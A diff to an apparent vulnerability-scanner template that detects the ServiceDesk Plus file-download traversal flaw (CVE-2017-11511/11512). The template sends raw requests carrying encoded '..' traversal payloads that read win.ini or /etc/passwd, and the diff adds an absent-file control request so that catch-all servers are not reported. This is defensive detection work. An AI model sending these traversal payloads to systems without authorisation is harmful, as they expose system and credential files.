@@ -25,7 +25,10 @@
 #     newer Tomcat connectors that reject a raw "\" in the request line (400)
 #     — the servlet sees the same decoded parameter;
 #   - the match requires an HTTP 200 status line, and win.ini must show both
-#     the [fonts] and [extensions] sections (not a lone word).
+#     the [fonts] and [extensions] sections (not a lone word);
+#   - absent-file control (#2384): after a read, the same request with a random
+#     missing directory inserted before the file must come back without file
+#     content (fail closed), so catch-all servers / honeypots are not reported.
 #
 # tcp_connect (raw HTTP/1.0) keeps the traversal bytes verbatim — reqwest would
 # normalise/encode them.
@@ -36,6 +39,10 @@ description: |
   servlets (/fosagent/repl/download-file and /fosagent/repl/download-snapshot)
   lets a remote attacker download arbitrary files. Confirmed by reading
   win.ini or /etc/passwd through the traversal and matching the file content.
+  After a read, the same request is sent for an absent file in a random missing
+  directory, and the finding is raised only when that control gets an HTTP
+  reply without file content, so a server that answers every path with the
+  same file is not reported.
 cves: [CVE-2017-11511, CVE-2017-11512]
 cvss: 7.5
 severity: high
@@ -52,15 +59,15 @@ references:
   - "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2017/CVE-2017-11512.yaml"
 
 steps:
-  # One raw HTTP/1.0 request per (servlet, encoding, target file); the match
-  # step below runs for each item and the first confirmed read stops the loop.
-  # Windows first: ServiceDesk Plus is mostly deployed on Windows.
-  - id: traversal-probe
-    action: tcp_connect
-    port: "{{port}}"
-    send: "GET /fosagent/repl/{{probe}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
-    timeout_secs: 10
-    store_as: probe_resp
+  # One raw HTTP/1.0 request per (servlet, encoding, target file); the loop
+  # group (the reset step carrying the loop and every step after it) runs per
+  # item and the first confirmed read stops the test. Windows first:
+  # ServiceDesk Plus is mostly deployed on Windows. Results are reset per item
+  # so a failed connect leaves an empty banner, not the previous item's reply.
+  - id: traversal-reset
+    action: set_var
+    var_name: probe_resp
+    var_value: {connected: false, banner: ""}
     loop:
       var: probe
       over:
@@ -80,14 +87,75 @@ steps:
         - 'download-snapshot?name=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows/win.ini'
         - 'download-snapshot?name=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd'
 
-  - id: file-content-match
+
+  - id: traversal-ctrl-reset
+    action: set_var
+    var_name: traversal_ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: traversal-hit-reset
+    action: set_var
+    var_name: traversal_hit
+    var_value: ""
+
+  - id: traversal-clean-reset
+    action: set_var
+    var_name: traversal_clean
+    var_value: false
+
+  - id: traversal-probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /fosagent/repl/{{probe}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: probe_resp
+
+  # No finding here: the reply carries the file. Raised below once the
+  # absent-file control is clean.
+  - id: traversal-match
     action: match
     source: probe_resp.banner
     # HTTP 200 + win.ini sections or a passwd root entry in the body.
     pattern: "^HTTP/1\\.[01] 200[\\s\\S]*?(root:[^:\\r\\n]*:0:0:|\\[fonts\\][\\s\\S]{0,2000}?\\[extensions\\])"
     on_match:
+      set_vars:
+        traversal_hit: "yes"
+
+  # Control: the same request with a random missing directory inserted before
+  # the file (same separator, same file name), so a server that keys a fake
+  # file on that name answers it too. ServiceDesk Plus answers without the file.
+  - id: traversal-control-path
+    action: script
+    condition: 'traversal_hit != ""'
+    code: |
+      ereg_replace("^(.*?)(%252f|%5c|%2f|/|\\\\)(etc|windows|winnt|boot\\.ini)", "${1}${2}noctis-absent-" + oob_token + "${2}${3}", probe, true)
+    store_as: traversal_ctrl_probe
+
+  - id: traversal-control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'traversal_hit != ""'
+    send: "GET /fosagent/repl/{{traversal_ctrl_probe}} HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: traversal_ctrl
+
+  # Fail closed: the control must have answered over HTTP, without any file content.
+  - id: traversal-control-verdict
+    action: script
+    condition: 'traversal_hit != ""'
+    code: |
+      let b = traversal_ctrl.banner;
+      type_of(b) == "string" && ereg("^HTTP/1\\.[01] [0-9]{3}", b) && !ereg("root:[^:\\r\\n]*:0:[01]:|\\[fonts\\]|\\[extensions\\]|\\[boot loader\\]|; for 16-bit app support", b)
+    store_as: traversal_clean
+
+  - id: traversal-report
+    action: match
+    source: traversal_hit
+    pattern: "^yes$"
+    condition: "traversal_clean == true"
+    on_match:
       finding:
         confidence_delta: 0.55
         qod: 75
-        evidence: "Arbitrary file read via GET /fosagent/repl/{{probe}} — OS file content returned: {{probe_resp.banner}}"
+        evidence: "Arbitrary file read via GET /fosagent/repl/{{probe}} returned OS file content; the same request for an absent file did not"
       stop: true
